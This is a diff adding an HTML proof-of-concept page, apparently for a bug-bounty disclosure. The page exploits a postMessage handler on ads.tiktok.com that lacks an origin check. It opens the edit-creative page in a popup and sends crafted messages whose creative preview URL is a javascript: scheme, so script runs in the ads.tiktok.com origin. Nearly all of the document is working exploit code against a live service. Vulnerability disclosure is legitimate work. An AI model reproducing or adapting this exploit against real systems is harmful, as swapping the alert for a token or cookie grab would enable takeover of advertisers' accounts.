@@ -1,0 +1,63 @@
+<!doctype html>
+<html>
+<head>
+<meta name="robots" content="noindex, nofollow">
+<meta charset="utf-8">
+<title>PoC 25854: ads.tiktok.com edit creative postMessage -> javascript: iframe XSS</title>
+<style>
+  body { font-family: sans-serif; margin: 20px; }
+  #log { white-space: pre-wrap; background: #f4f4f4; padding: 10px; border: 1px solid #ccc; }
+  button { font-size: 16px; padding: 8px 16px; }
+</style>
+</head>
+<body>
+<h1>PoC 25854: ads.tiktok.com postMessage injection -> javascript: instant-page iframe</h1>
+<p>Own test account only. This page (tanknight.blog) opens the ads.tiktok.com edit creative page in a popup, then sends it the
+<code>sidebarAndCampaign</code> and <code>flowTokensFormData</code> window messages. The edit page listens for these messages
+with no origin check (K(window, "message", ({data}) =&gt; data.type === "flowTokensFormData")). The injected creative has
+<code>creativeType: 103</code> and <code>pagePreviewUrl: "javascript:alert(document.domain)//"</code>.
+The preview renders <x-ix-ad-iframe src="javascript:alert(document.domain)//">, which runs in the ads.tiktok.com origin.</p>
+<button id="go">Open ads.tiktok.com edit page and send messages</button>
+<div id="log"></div>
+<script>
+var EDIT = 'https://ads.tiktok.com/i18n/creation/edit/creative?is_workflow=1&aadvid=7725318756934795265&campaign_id=1886123761950737&adgroup_id=1886123761950999&creative_id=abc&objective_type=1&newbie_enable_back=1&is_aco=0';
+var logEl = document.getElementById('log');
+function log(s) { logEl.textContent += new Date().toISOString().slice(11,23) + ' ' + s + '\n'; }
+function run() {
+  var popupName = 'zq25854poc_' + Date.now();
+  log('opening popup ' + popupName + ' -> ' + EDIT);
+  var w = window.open(EDIT, popupName);
+  log('popup ref: ' + (w ? 'obtained' : 'BLOCKED'));
+  if (!w) return;
+  var campaignFormData = { id: '1886123761950737', campaignId: '1886123761950737', objectiveType: 1 };
+  var adgroupFormData = { baseInfo: { externalType: 102, inventoryFlow: [3000], country: [6252001], objectiveType: 1 } };
+  var creativeFormData = {
+    creative_info: {
+      '0': [{
+        creativeName: 'ZQ25854POC',
+        creativeType: 103,
+        pageId: '',
+        pagePreviewUrl: "javascript:alert(document.domain)//",
+        cardId: 'CARDX',
+        videoInfo: { vid: 'v123456789', playUrl: 'https://example.com/a.mp4', width: 720, height: 1280, duration: 5, coverUrl: '', coverUri: '', fileName: 'a.mp4', name: 'a', itemSource: 0 },
+        imageInfo: [],
+        callToAction: 'LEARN_MORE',
+        externalUrl: 'https://example.com/',
+        itemSource: 0
+      }]
+    },
+    playable_url: ''
+  };
+  setTimeout(function () {
+    log('posting sidebarAndCampaign to popup *');
+    w.postMessage({ type: 'sidebarAndCampaign', data: { sidebarBriefInfoList: [], campaignFormData: campaignFormData } }, '*');
+    setTimeout(function () {
+      log('posting flowTokensFormData to popup * (creativeType 103, pagePreviewUrl javascript:alert(document.domain)//)');
+      w.postMessage({ type: 'flowTokensFormData', data: { campaignFormData: campaignFormData, adgroupFormData: adgroupFormData, creativeFormData: creativeFormData, creativeList: [] } }, '*');
+    }, 400);
+  }, 9000);
+}
+document.getElementById('go').addEventListener('click', run);
+</script>
+</body>
+</html>
